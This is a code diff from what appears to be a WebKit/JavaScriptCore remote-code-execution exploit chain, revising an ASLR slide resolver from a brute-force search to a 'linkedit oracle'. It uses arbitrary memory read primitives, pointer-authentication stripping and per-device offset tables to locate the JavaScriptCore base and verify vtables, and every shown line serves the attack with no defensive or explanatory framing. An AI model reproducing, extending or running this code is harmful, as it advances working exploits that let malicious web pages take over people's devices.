@@ -9406,65 +9406,62 @@ const device_chipset = {
           const _isPtr = (v) => { const n = _bare(v); return n >= 0x100000000n && n < 0x10000000000n; };
           const _ctxOf = (o) => o.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
           const _vtOf  = (o) => o.WebCore__DedicatedWorkerGlobalScope_vtable;
+          const _HEAP_LO = 0x1c0000000n;
+          const _HEAP_HI = 0x1f8000000n;
+          const _inHeap = (v) => { const n = _bare(v); return n >= _HEAP_LO && n < _HEAP_HI && (n & 7n) === 0n; };
 
           function _probeSlide(s, o) {
             if ((s & 0xfffn) !== 0n) return false;
             let p; try { p = _bare(read64(_ctxOf(o) + s)); } catch (e) { return false; }
-            if (!_isPtr(p)) return false;
+            if (!_inHeap(p)) return false;
             let len; try { len = Number(read32(p - 4n)); } catch (e) { return false; }
             if (!(len > 0 && len <= 64)) return false;
             const want = _vtOf(o).noPAC() + s;
             for (let i = 0; i < len; i++) {
               let e; try { e = _bare(read64(p + 0x30n * BigInt(i) + 0x20n)); } catch (err) { continue; }
-              if (!_isPtr(e)) continue;
+              if (!_inHeap(e)) continue;
               let vt; try { vt = read64(e).noPAC(); } catch (err) { continue; }
               if (vt === want) return true;
             }
             return false;
           }
 
-          /* ---- v49: model+slide resolver, 0x1000 granular, vtable-verified ---- */
+          /* ---- v51: linkedit oracle, no parseFloat/pthread_create dependency ---- */
           let _brute_slide = null;
-          const _MAGIC = 0x100000cfeedfacfn;
-          const _Jb = Array.from(new Set(Object.keys(rce_offsets).map(function (k) { return rce_offsets[k].jsc_base; })));
+          let _hit = 'none';
           const _mkOrder = Object.keys(rce_offsets).sort(function (a, b) {
             const am = p_deviceModel && a.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
             const bm = p_deviceModel && b.indexOf(p_deviceModel + '_') === 0 ? 1 : 0;
             return bm - am;
           });
-          let _tries = 0;
-          let _hit = 'none';
+          let _le = 0n;
+          try { _le = _linkeditOf(jsc_base); } catch (e) { _le = 0n; }
+          print('jsc_le: ' + _le.hex());
           let _bestScore = 0;
           let _bestModel = null;
           let _bestSlide = null;
-          try {
-            outer: for (const _mk of _mkOrder) {
+          if (_le) {
+            for (const _mk of _mkOrder) {
               const _o = rce_offsets[_mk];
-              for (const _J of _Jb) {
-                const _s0 = jsc_base - _J;
-                for (let _d = -0x8000n; _d <= 0x8000n; _d += 0x1000n) {
-                  const _s = _s0 + _d;
-                  _tries++;
-                  if ((_s & 0xfffn) !== 0n) continue;
-                  if (!_probeSlide(_s, _o)) continue;
-                  let _mg = 0n; try { _mg = read64(_J + _s); } catch (e) { _mg = 0n; }
-                  const _sc = _mg === _MAGIC ? 2 : 1;
-                  print('CAND ' + _mk + ' slide ' + _s.hex() + ' score ' + _sc);
-                  if (_sc > _bestScore) { _bestScore = _sc; _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex() + ' s' + _sc; }
-                  if (_sc === 2) break outer;
-                }
-              }
+              if (typeof _o.pthread_linkedit !== 'bigint') continue;
+              const _s = jsc_base - _o.jsc_base;
+              if ((_s & 0xfffn) !== 0n) continue;
+              if (_o.pthread_linkedit + _s !== _le) continue;
+              const _pv = _probeSlide(_s, _o);
+              const _sc = _pv ? 2 : 1;
+              print('CAND ' + _mk + ' slide ' + _s.hex() + ' score ' + _sc + (_pv ? '' : ' ctxfail'));
+              if (_sc > _bestScore) { _bestScore = _sc; _bestModel = _mk; _bestSlide = _s; _hit = _mk + '@' + _s.hex() + ' s' + _sc; }
+              if (_sc === 2) break;
             }
-          } finally {
-            print('brute done tries=' + _tries + ' hit=' + _hit);
           }
+          print('brute done hit=' + _hit);
           if (_bestModel) {
             device_model = _bestModel; p_deviceModel = _bestModel;
             _brute_slide = _bestSlide;
             _best = rce_offsets[_bestModel].jsc_base + _bestSlide;
-            if (_bestScore < 2) print('WARN ctx verified but jsc_base magic miss, table inconsistent');
+            if (_bestScore < 2) print('WARN ctx verify failed, linkedit equation only');
           } else {
-            print('brute failed: no model/slide pair verified');
+            print('brute failed: no model matches linkedit ' + _le.hex());
           }
 
 if (!device_model) {
